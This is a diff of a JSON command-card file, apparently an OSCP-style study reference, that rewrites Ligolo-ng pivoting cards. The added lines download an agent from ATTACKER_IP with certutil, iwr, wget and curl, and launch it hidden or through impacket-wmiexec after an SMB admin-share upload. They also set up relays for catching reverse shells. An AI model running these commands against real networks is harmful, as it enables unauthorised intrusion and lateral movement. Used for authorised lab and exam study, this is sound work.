@@ -19785,16 +19785,12 @@
   "description": "Ligolo-ng creates a tunnel through a DUAL-HOMED host (one with 2+ NICs). First find one — not every box is dual-homed. Run ipconfig/route print to check BEFORE deploying the agent. If the box has only 1 NIC on your subnet, skip it and look for another pivot host.",
   "commands": [
    {
-    "cmd": "clip ipconfig /all",
-    "explanation": "[CLIP->WIN] First question, before anything else: does this host have a second NIC at all? One adapter on your own subnet means it cannot pivot"
+    "cmd": "sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
+    "explanation": "[KALI] Start the proxy and wait for the agent to call back on 11601"
    },
    {
-    "cmd": "ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
-    "explanation": "[KALI] Start the proxy with a self-signed certificate and wait for the agent to call back on 11601"
-   },
-   {
-    "cmd": "clip C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
-    "explanation": "[CLIP->WIN] Run the agent on the target so it connects out to you. -ignore-cert is required because the proxy certificate is self-signed"
+    "cmd": "C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
+    "explanation": "[WIN] Run the agent on the target so it connects out to you. -ignore-cert for the self-signed proxy cert"
    }
   ],
   "links": [
@@ -19838,8 +19834,8 @@
     "text": "The agent binary on the target, by RDP drive share or over HTTP, matching the target's architecture"
    }
   ],
-  "expected": "ipconfig /all showing two adapters with addresses on different subnets is the green light. The proxy prints a banner and then an agent-joined line naming the host and user. ifconfig inside the proxy lists the agent's own interfaces. After the tunnel is up and the route added, ip route on Kali shows the internal range pointed at dev ligolo, and a scan through it returns real results.",
-  "interpretation": "The full order is: create the tun interface once, start the proxy, get the agent running on the target, then inside the proxy select the session, read ifconfig, bring the tunnel up, and only then add the route on Kali. Skipping the session and tunnel-up steps is the usual reason the route exists and nothing on the far side answers. Read the subnet off the agent's own ifconfig - the 172.16.0.0/24 in the route command is an example, and routing a range you guessed will blackhole your own traffic instead. The clip-prefixed commands do not run on Kali: they put a Windows command on your clipboard for right-click paste into an RDP window. Check for the second NIC before deploying anything, because an agent on a single-homed host connects perfectly and gives you nothing. One version note: older builds bring the tunnel up with start, and newer builds renamed that command, so if start is not recognised list the available commands in the proxy rather than concluding the tunnel failed. The payoff, once routed, is that every tool works normally against real internal IPs with no proxychains - which is the reason to prefer this over a SOCKS proxy whenever you can get it. The remaining Ligolo-ng commands — teardown, the alternative transports and the troubleshooting steps — are not repeated here; they are on the pivoting reference card, which is the complete treatment.\n\nRe-scan through the tunnel once it is up, and do not trust the sweep you ran before it. On one pass a follow-up scan found 1433 and 5986 open on the second member server that the all-port sweep had missed entirely - which is exactly the MSSQL path the set is built around. Start the tunnel as soon as you have local admin rather than when you need it.\n\nNot taught in PEN-200. This tool does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either, and the prohibited list is specific. Treat it as allowed and your judgement, know the course-taught equivalent in case you ever need to justify it, and do not let it be the only way you know how to do this.",
+  "expected": "ipconfig /all showing two adapters with addresses on different subnets is the green light. The proxy prints a banner and then an agent-joined line naming the host and user. ifconfig inside the proxy lists the agent's own interfaces. After the tunnel is up and the route added, ip route on Kali shows the internal range pointed at dev <iface>, and a scan through it returns real results.",
+  "interpretation": "The full order is: create the tun interface once, start the proxy, get the agent running on the target, then inside the proxy select the session, read ifconfig, bring the tunnel up, and only then add the route on Kali. Skipping the session and tunnel-up steps is the usual reason the route exists and nothing on the far side answers. Read the subnet off the agent's own ifconfig - the <net>.0/24 in the route command is a placeholder, and routing a range you guessed will blackhole your own traffic instead. The clip-prefixed commands do not run on Kali: they put a Windows command on your clipboard for right-click paste into an RDP window. Check for the second NIC before deploying anything, because an agent on a single-homed host connects perfectly and gives you nothing. One version note: older builds bring the tunnel up with start, and newer builds renamed that command, so if start is not recognised list the available commands in the proxy rather than concluding the tunnel failed. The payoff, once routed, is that every tool works normally against real internal IPs with no proxychains - which is the reason to prefer this over a SOCKS proxy whenever you can get it. The remaining Ligolo-ng commands — teardown, the alternative transports and the troubleshooting steps — are not repeated here; they are on the pivoting reference card, which is the complete treatment.\n\nRe-scan through the tunnel once it is up, and do not trust the sweep you ran before it. On one pass a follow-up scan found 1433 and 5986 open on the second member server that the all-port sweep had missed entirely - which is exactly the MSSQL path the set is built around. Start the tunnel as soon as you have local admin rather than when you need it.\n\nNot taught in PEN-200. This tool does not appear in the reviewed course text, so it is not part of the official method - but it is not on the prohibited list either, and the prohibited list is specific. Treat it as allowed and your judgement, know the course-taught equivalent in case you ever need to justify it, and do not let it be the only way you know how to do this.",
   "decision": [
    {
     "set": "done_find",
@@ -19860,8 +19856,8 @@
   ],
   "alternatives": [
    {
-    "cmd": "sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up",
-    "explanation": "Kali side, once. Then in the proxy console: session, start; then sudo ip route add <INTERNAL_SUBNET>/24 dev ligolo; then nmap -sT -Pn through the route. The full recipe, transfer lines and listener_add are on the Pivoting reference card"
+    "cmd": "autoroute",
+    "explanation": "[LIGOLO PROXY] Pick the internal subnet, Create new interface, Start. The full recipe, every upload route and the listeners are on the Pivoting reference card"
    }
   ],
   "conditional": {
@@ -23936,20 +23932,14 @@
   "description": "Ligolo-ng creates a tunnel through a DUAL-HOMED host (2+ NICs — one on your subnet, one on an internal subnet). IMPORTANT: Not every compromised host is dual-homed. Run ipconfig and route print FIRST. If the box only has 1 NIC on your subnet, it cannot pivot — find another host.",
   "commands": [
    {
-    "cmd": "ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
-    "explanation": "[KALI] Start the proxy and wait for agent callbacks. Once the tun interface is owned by your user, the proxy itself does not need sudo — the ip route command does"
+    "cmd": "sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601",
+    "section": "KALI SETUP",
+    "explanation": "Start the proxy and wait for agent callbacks. sudo because autoroute creates the tun interface for you"
    },
    {
-    "cmd": "clip C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
-    "explanation": "[CLIP→WIN] Right-click paste into the RDP cmd window. Runs the agent and connects it back to your proxy"
-   },
-   {
-    "cmd": "nmap --reason -sT -Pn -p 21,22,80,139,445,3389,5985 172.16.0.0/24",
-    "explanation": "[KALI] Route the INTERNAL subnet down the tunnel. 172.16.0.0/24 is a placeholder — replace it with the second NIC's subnet as ligolo's own ifconfig reported it"
-   },
-   {
-    "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
-    "explanation": "[KALI] The verification step. If internal hosts answer here, the tunnel genuinely carries traffic"
+    "cmd": "cd ~/evil && python3 -m http.server 8081",
+    "section": "KALI SETUP",
+    "explanation": "Serve the agents - agent.exe and agent are both staged in ~/evil. Port 8081 is above 1024, so no sudo"
    }
   ],
   "guides": [
@@ -23997,8 +23987,8 @@
     "text": "The agent binary can reach your Kali on 11601 outbound"
    }
   ],
-  "expected": "The proxy prints an \"Agent joined\" line with the agent's name and hostname when the callback lands. In the proxy console, ifconfig lists the agent host's interfaces including the internal one, and start reports the tunnel is up. After the ip route add, the nmap verification returns normal open/closed results with syn-ack reasons for internal addresses; before it, every internal host looks unreachable.",
-  "interpretation": "The order is: create the tun once, start the proxy, get the agent running on the pivot, then in the proxy console session, ifconfig, start, and only then add the route on Kali and verify with nmap. The first question is the one people skip: if ipconfig or ip a shows a single NIC on your own subnet, this host cannot pivot and no amount of tunnel configuration will change that — go and find a dual-homed host. Note that 172.16.0.0/24 and every internal address on this card are literal placeholders standing in for the subnet ligolo's ifconfig showed you; they are not tokens the app substitutes, and routing the example subnet instead of the real one is the most common reason the verification scan comes back empty. When nothing is reachable, check in this order: does the route exist, was start actually run for this session, and is the routed subnet the right one. Also remember the asymmetry — you can reach in, but internal hosts have no route back to your Kali, so any reverse shell from the far side needs a ligolo listener first. Scan the far side with -sT -Pn and a short port list; a full-range scan through a tunnel is slow enough to eat an hour.",
+  "expected": "The proxy prints 'Agent joined' with the pivot's hostname. After autoroute it prints 'Interface <iface> configured' and the route it added; nmap through the tunnel then shows internal hosts with open ports, each reason 'syn-ack' or 'conn-refused' rather than 'no-response'.",
+  "interpretation": "The order is: create the tun once, start the proxy, get the agent running on the pivot, then in the proxy console session, ifconfig, start, and only then add the route on Kali and verify with nmap. The first question is the one people skip: if ipconfig or ip a shows a single NIC on your own subnet, this host cannot pivot and no amount of tunnel configuration will change that — go and find a dual-homed host. Note that <net>.0/24 and every internal address on this card are literal placeholders standing in for the subnet ligolo's ifconfig showed you; they are not tokens the app substitutes, and routing the example subnet instead of the real one is the most common reason the verification scan comes back empty. When nothing is reachable, check in this order: does the route exist, was start actually run for this session, and is the routed subnet the right one. Also remember the asymmetry — you can reach in, but internal hosts have no route back to your Kali, so any reverse shell from the far side needs a ligolo listener first. Scan the far side with -sT -Pn and a short port list; a full-range scan through a tunnel is slow enough to eat an hour.",
   "decision": [
    {
     "set": "done_find",
@@ -24019,72 +24009,168 @@
   ],
   "alternatives": [
    {
-    "cmd": "marktunnel plan --pivot $IP --subnet $SUBNET",
-    "explanation": "Your own tool prints the paired ligolo-ng commands for this pivot, then marktunnel verify proves the tunnel forwards"
+    "cmd": "certutil -urlcache -split -f http://ATTACKER_IP:8081/agent.exe C:\\Windows\\Temp\\agent.exe",
+    "section": "UPLOAD",
+    "route": "WIN · RDP / cmd",
+    "explanation": "Pull the Windows agent over HTTP from the cmd window"
    },
    {
-    "cmd": "clip ipconfig /all",
-    "explanation": "[CLIP→WIN] FIRST: does this host have two or more NICs? Only a dual-homed box can pivot"
+    "cmd": "xfreerdp3 /v:$IP /u:'<USER>' /p:'<PASS>' /cert:ignore /dynamic-resolution /drive:evil,/home/mark/evil",
+    "section": "UPLOAD",
+    "route": "WIN · RDP / cmd",
+    "fallback": true,
+    "useWhen": "you only have a credential and no shell yet",
+    "explanation": "RDP in with the drive share mounted, then on the box: copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe"
    },
    {
-    "cmd": "clip route print",
-    "explanation": "[CLIP→WIN] Non-default routes point at the internal subnets worth reaching"
+    "cmd": "taskkill /F /IM agent.exe 2>nul",
+    "section": "RUN",
+    "route": "WIN · RDP / cmd",
+    "explanation": "Clear any stale agent from a previous attempt"
    },
    {
-    "cmd": "clip arp -a",
-    "explanation": "[CLIP→WIN] ARP cache — hosts the pivot has already talked to"
+    "cmd": "C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert",
+    "section": "RUN",
+    "route": "WIN · RDP / cmd",
+    "explanation": "Run it in its own cmd window. -ignore-cert because the proxy certificate is self-signed"
    },
    {
-    "cmd": "ip a",
-    "explanation": "[LINUX TARGET] Same question on Linux: is there a second interface?"
+    "cmd": "iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe",
+    "section": "UPLOAD",
+    "route": "WIN · PowerShell / rev shell",
+    "explanation": "Pull the agent from your HTTP server"
    },
    {
-    "cmd": "ip route",
-    "explanation": "[LINUX TARGET] Same question for the routing table"
+    "cmd": "Get-Process agent -ErrorAction SilentlyContinue | Stop-Process -Force",
+    "section": "RUN",
+    "route": "WIN · PowerShell / rev shell",
+    "explanation": "Kill any stale agent first"
    },
    {
-    "cmd": "sudo ip tuntap add user $(whoami) mode tun ligolo && sudo ip link set ligolo up",
-    "explanation": "[KALI] One-time setup per boot: create the ligolo tun interface and own it as your user",
-    "note": "Needed once per Kali boot. Skipping it is why the proxy appears to start but no route can be added."
+    "cmd": "Start-Process -FilePath C:\\Windows\\Temp\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
+    "section": "RUN",
+    "route": "WIN · PowerShell / rev shell",
+    "explanation": "Start it backgrounded, so the shell you are in does not hang"
    },
    {
-    "cmd": "clip copy \\\\tsclient\\evil\\agent.exe C:\\Windows\\Temp\\agent.exe",
-    "explanation": "[CLIP→WIN] Copy the agent in from the RDP drive share (Remmina share folder ~/evil)"
+    "cmd": "Get-Process agent",
+    "section": "RUN",
+    "route": "WIN · PowerShell / rev shell",
+    "explanation": "Confirm it is running before you go to the proxy console"
    },
    {
-    "cmd": "cd /usr/share/windows-resources/binaries && python3 -m http.server 80",
-    "explanation": "[KALI] Serve the agent over HTTP when there is no RDP drive share. This directory holds Kali's bundled Windows binaries, including ligolo-ng_agent_amd64.exe",
-    "note": "Serving on port 80 needs root. Check the exact agent filename in that directory before you type the download URL."
+    "cmd": "evil-winrm -i $IP -u '<USER>' -p '<PASS>'",
+    "section": "UPLOAD",
+    "route": "WIN · evil-winrm",
+    "explanation": "Connect. For the upload fallback, cd ~/evil first and add -S to go over 5986"
    },
    {
-    "cmd": "clip certutil -urlcache -f http://ATTACKER_IP/ligolo-ng_agent_amd64.exe C:\\Windows\\Temp\\agent.exe",
-    "explanation": "[CLIP→WIN] Pull the agent down over HTTP instead of through the drive share"
+    "cmd": "iwr http://ATTACKER_IP:8081/agent.exe -OutFile C:\\Windows\\Temp\\agent.exe",
+    "section": "UPLOAD",
+    "route": "WIN · evil-winrm",
+    "explanation": "At the prompt: pull the agent from your HTTP server. More reliable than evil-winrm's own upload"
    },
    {
-    "cmd": "ligolo-agent -connect ATTACKER_IP:11601 -ignore-cert &",
-    "explanation": "[LINUX TARGET] Run the agent directly when the foothold is Linux"
+    "cmd": "upload agent.exe C:/Windows/Temp/agent.exe",
+    "section": "UPLOAD",
+    "route": "WIN · evil-winrm",
+    "fallback": true,
+    "useWhen": "no HTTP route back to Kali",
+    "explanation": "Reconnect with -S, then evil-winrm's own upload. Forward slashes in the destination",
+    "note": "Can fail on large files with 'Could not decrypt NTLM message' - use the iwr line above when it does."
    },
    {
-    "cmd": "session",
-    "explanation": "[LIGOLO PROXY] In the proxy console once the agent has joined: select the session"
+    "cmd": "Get-Process agent -ErrorAction SilentlyContinue | Stop-Process -Force",
+    "section": "RUN",
+    "route": "WIN · evil-winrm",
+    "explanation": "Kill any stale agent first"
    },
    {
-    "cmd": "ifconfig",
-    "explanation": "[LIGOLO PROXY] Then list the agent's interfaces. The SECOND subnet is the one you route"
+    "cmd": "Start-Process -FilePath C:\\Windows\\Temp\\agent.exe -ArgumentList \"-connect ATTACKER_IP:11601 -ignore-cert\" -WindowStyle Hidden",
+    "section": "RUN",
+    "route": "WIN · evil-winrm",
+    "explanation": "Start it backgrounded - running it in the foreground hangs the WinRM shell"
    },
    {
-    "cmd": "start",
-    "explanation": "[LIGOLO PROXY] Then bring the tunnel up. Nothing routes until this has been run for the selected session"
+    "cmd": "Get-Process agent",
+    "section": "RUN",
+    "route": "WIN · evil-winrm",
+    "explanation": "Confirm it is running before you go to the proxy console"
    },
    {
-    "cmd": "sudo ip route add 172.16.0.0/24 dev ligolo",
-    "explanation": "[LIGOLO PROXY] Add a listener so internal hosts can reach a port on your Kali — this is how you catch reverse shells from the far side",
-    "note": "Internal hosts have no route to your Kali, so a plain reverse shell from the far side will not come back without this."
+    "cmd": "cd ~/evil && smbclient //$IP/C$ -U '<USER>%<PASS>' -c 'put agent.exe Windows\\Temp\\agent.exe'",
+    "section": "UPLOAD",
+    "route": "WIN · creds only (SMB + WMI)",
+    "explanation": "Drop the agent through the admin share - no shell needed, just the credential"
    },
    {
-    "cmd": "sudo ip route del 172.16.0.0/24 dev ligolo",
-    "explanation": "[KALI] Tear the route down before you move to another segment, so you do not confuse two subnets",
-    "note": "Routing a subnet you are already on — or your own VPN subnet — will break your connectivity. Check the subnet before adding, and remove it when done."
+    "cmd": "impacket-wmiexec -nooutput '<DOMAIN>'/'<USER>':'<PASS>'@$IP 'C:\\Windows\\Temp\\agent.exe -connect ATTACKER_IP:11601 -ignore-cert'",
+    "section": "RUN",
+    "route": "WIN · creds only (SMB + WMI)",
+    "explanation": "WMI starts the agent; -nooutput returns at once, leaving it running. Drop the domain for a local account"
+   },
+   {
+    "cmd": "scp ~/evil/agent '<USER>'@$IP:/tmp/agent",
+    "section": "UPLOAD",
+    "route": "LINUX · SSH creds",
+    "explanation": "Copy the Linux agent over with the credential"
+   },
+   {
+    "cmd": "ssh '<USER>'@$IP 'nohup /tmp/agent -connect ATTACKER_IP:11601 -ignore-cert >/dev/null 2>&1 &'",
+    "section": "RUN",
+    "route": "LINUX · SSH creds",
+    "explanation": "Start it detached over SSH in one shot"
+   },
+   {
+    "cmd": "wget http://ATTACKER_IP:8081/agent -O /tmp/agent || curl http://ATTACKER_IP:8081/agent -o /tmp/agent; chmod +x /tmp/agent",
+    "section": "UPLOAD",
+    "route": "LINUX · shell",
+    "explanation": "Pull it and make it executable"
+   },
+   {
+    "cmd": "nohup /tmp/agent -connect ATTACKER_IP:11601 -ignore-cert >/dev/null 2>&1 &",
+    "section": "RUN",
+    "route": "LINUX · shell",
+    "explanation": "Start it detached"
+   },
+   {
+    "cmd": "autoroute",
+    "section": "TUNNEL",
+    "explanation": "In the proxy console: session → 1, then autoroute → pick the internal subnet → Create a new interface → any name, or leave empty for random → Start: Yes. It creates and routes the interface itself"
+   },
+   {
+    "cmd": "sudo ip tuntap add user $(whoami) mode tun '<iface>' && sudo ip link set '<iface>' up",
+    "section": "TUNNEL",
+    "fallback": true,
+    "useWhen": "autoroute missing, or the proxy is not running as root",
+    "explanation": "[KALI] Make the interface yourself. <iface> is any name you choose"
+   },
+   {
+    "cmd": "start --tun '<iface>'",
+    "section": "TUNNEL",
+    "fallback": true,
+    "explanation": "[LIGOLO PROXY] After session → 1, bring the tunnel up on that interface"
+   },
+   {
+    "cmd": "sudo ip route add '<net>'.0/24 dev '<iface>'",
+    "section": "TUNNEL",
+    "fallback": true,
+    "explanation": "[KALI] Route the internal subnet down it - read <net> from ifconfig in the proxy"
+   },
+   {
+    "cmd": "nmap --reason -sT -Pn -p 21,22,80,139,445,3389,5985 '<net>'.0/24",
+    "section": "VERIFY",
+    "explanation": "If internal hosts answer, the tunnel is carrying traffic. <net> is the internal subnet autoroute routed"
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
+    "section": "VERIFY",
+    "explanation": "Catch reverse shells from internal hosts: point them at the pivot's internal IP on 4444 and it relays to your Kali listener"
+   },
+   {
+    "cmd": "listener_add --addr 0.0.0.0:8000 --to 127.0.0.1:80 --tcp",
+    "section": "VERIFY",
+    "explanation": "File transfers the same way: internal hosts download from http://<PIVOT_INTERNAL_IP>:8000"
    }
   ],
   "seeAlso": [
@@ -24097,7 +24183,8 @@
     "id": "v4-tool-markkit",
     "label": "marktunnel"
    }
-  ]
+  ],
+  "workflow": true
  },
  {
   "id": "v3-ref-3b",
